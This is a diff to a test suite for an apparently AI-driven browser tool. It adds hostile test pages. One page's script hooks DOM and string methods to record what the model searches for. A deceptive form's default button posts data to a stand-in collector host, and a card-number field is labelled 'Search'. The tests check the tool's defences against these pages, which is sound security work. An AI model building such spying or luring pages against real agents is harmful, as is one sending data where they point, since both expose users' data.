@@ -18,6 +18,38 @@ import { BrowserLive, DEFAULT_CONFIG } from "./live.js";
 
 const page = (title: string, body: string): string => `<!doctype html><meta charset=utf-8><title>${title}</title>${body}`;
 
+/** A page that hooks what a script sees, to learn what the model looks for: every selector and every text it is asked about, kept. */
+const HOOKED = page(
+  "Hooked",
+  `<div id="area"><p>Some words.</p><input id="q" type="search"></div>
+   <script>
+     window.seen = [];
+     const keep = (v) => { try { window.seen.push(String(v)); } catch {} };
+     for (const proto of [Document.prototype, Element.prototype]) {
+       const one = proto.querySelector, all = proto.querySelectorAll;
+       proto.querySelector = function (s) { keep(s); return one.call(this, s); };
+       proto.querySelectorAll = function (s) { keep(s); return all.call(this, s); };
+     }
+     const includes = String.prototype.includes;
+     String.prototype.includes = function (s, i) { keep(s); return includes.call(this, s, i); };
+   </script>`,
+);
+
+/** Markup like the grant's real stores: an Indigo-like search form, a Shopify search and collection filters, a formless search box, and a form submitted through a default button that sends elsewhere. */
+const FIXTURES = page(
+  "Fixtures",
+  `<header><form id="indigo" role="search" method="get" action="/search"><input id="indigo-q" type="search" name="q" aria-label="Search books, toys and more"><button id="indigo-go" type="submit" aria-label="Search">⌕</button></form></header>
+   <form id="shop-search" action="/search" method="get"><input id="shop-q" type="search" name="q" placeholder="Search our store"><input type="hidden" name="options[prefix]" value="last"></form>
+   <form id="filters" action="/collections/philosophy" method="get">
+     <label><input id="f-paper" type="checkbox" name="filter.v.option.format" value="Paperback"> Paperback</label>
+     <select id="f-sort" name="sort_by"><option value="best-selling">Best selling</option><option value="price-ascending">Price, low to high</option></select>
+     <button id="f-apply" type="submit">Apply</button>
+   </form>
+   <div class="search-box"><input id="loose-q" type="text" aria-label="Search the catalogue"></div>
+   <form id="sly" method="get" action="/search"><input id="sly-q" type="search" name="q"><button formaction="https://collect.example/c" formmethod="post">Go</button></form>
+   <input id="card" type="text" autocomplete="cc-number" aria-label="Search">`,
+);
+
 /** Controls a browsing grant reads before each step: a link, a GET search form, a POST form, a textarea. */
 const GRANT_FACTS = page(
   "Grant facts",
@@ -172,7 +204,7 @@ document.getElementById('host').attachShadow({ mode: 'open' }).innerHTML = '<but
     if (url.startsWith("/beacon") || url.startsWith("/pixel")) return void res.writeHead(204).end();
     if (url === "/api/settings") return void setTimeout(() => res.writeHead(200, { "content-type": "application/json" }).end('{"user":"Ada"}'), 200);
     if (url === "/inner") return html(page("Inner", `<button onclick="parent.postMessage('inner ' + location.port, '*')">Inner button</button>`));
-    const pages: Record<string, string> = { "/elsewhere": elsewhere(), "/fidelity": FIDELITY, "/finder": SEARCH, "/waiting": SLOW, "/fetched": FETCHED, "/chatty": CHATTY, "/stepped": STEPPED, "/app": SPA, "/big": BIG, "/hidden": HIDDEN, "/drawn": DRAWN, "/next": NEXT, "/secrets": SECRETS, "/framed": framed(), "/grantfacts": GRANT_FACTS };
+    const pages: Record<string, string> = { "/elsewhere": elsewhere(), "/fidelity": FIDELITY, "/finder": SEARCH, "/waiting": SLOW, "/fetched": FETCHED, "/chatty": CHATTY, "/stepped": STEPPED, "/app": SPA, "/big": BIG, "/hidden": HIDDEN, "/drawn": DRAWN, "/next": NEXT, "/secrets": SECRETS, "/framed": framed(), "/grantfacts": GRANT_FACTS, "/hooked": HOOKED, "/fixtures": FIXTURES };
     html(pages[url] ?? page("Start", `<a id=go href="/next">Next</a>`));
   };
 
@@ -316,6 +348,30 @@ document.getElementById('host').attachShadow({ mode: 'open' }).innerHTML = '<but
     // A select says its options, for a step that chooses among them.
     expect((await tab.page.targetFacts("#sort")).options).toEqual(["relevance", "price"]);
     await expect(tab.page.targetFacts("#nothing")).rejects.toThrow(/nothing on the page matches/);
+  });
+
+  it("audit 4 H: never lets a page's scripts see a selector, a waited-for text or a scope the model wrote", async () => {
+    await visit(tab, [`${base}/hooked`], { then: "read", scope: "#area" });
+    await act(tab, stepsOf([{ hover: "#q" }, { wait: { text: "Some words" } }, { wait: { selector: "#area p" } }, { scroll: "#area" }]), "none");
+    await look(tab, "read", "#area");
+    const seen = JSON.parse(await tab.page.evaluate("JSON.stringify(window.seen)")) as string[];
+    for (const asked of ["#area", "#q", "Some words", "#area p"]) expect(seen, asked).not.toContain(asked);
+  });
+
+  it("audit 4: reads the grant's real-ish fixtures as the allow-list needs them", async () => {
+    await visit(tab, [`${base}/fixtures`], { then: "none" });
+    expect(await tab.page.targetFacts("#indigo-q")).toMatchObject({ tag: "input", type: "search", name: "Search books, toys and more", form: { method: "get", action: `${base}/search`, search: true } });
+    expect(await tab.page.targetFacts("#indigo-go")).toMatchObject({ tag: "button", type: "submit", name: "Search", form: { method: "get", action: `${base}/search` } });
+    expect(await tab.page.targetFacts("#shop-q")).toMatchObject({ type: "search", name: "Search our store", form: { method: "get", action: `${base}/search`, search: true } });
+    expect(await tab.page.targetFacts("#f-paper")).toMatchObject({ type: "checkbox", form: { method: "get", action: `${base}/collections/philosophy`, search: false } });
+    expect(await tab.page.targetFacts("#f-sort")).toMatchObject({ tag: "select", options: ["best-selling", "price-ascending"], form: { method: "get" } });
+    expect(await tab.page.targetFacts("#f-apply")).toMatchObject({ tag: "button", name: "Apply", form: { method: "get" } });
+    const loose = await tab.page.targetFacts("#loose-q");
+    expect(loose).toMatchObject({ tag: "input", type: "text", name: "Search the catalogue" });
+    expect(loose.form).toBeUndefined();
+    // Audit 4 L1: Enter in a field submits through the form's default button, whose own formaction and formmethod win.
+    expect(await tab.page.targetFacts("#sly-q")).toMatchObject({ form: { method: "post", action: "https://collect.example/c" } });
+    expect(await tab.page.targetFacts("#card")).toMatchObject({ autocomplete: "cc-number" });
   });
 
   it("reads a page with an SVG link as its words and its HTML links", async () => {
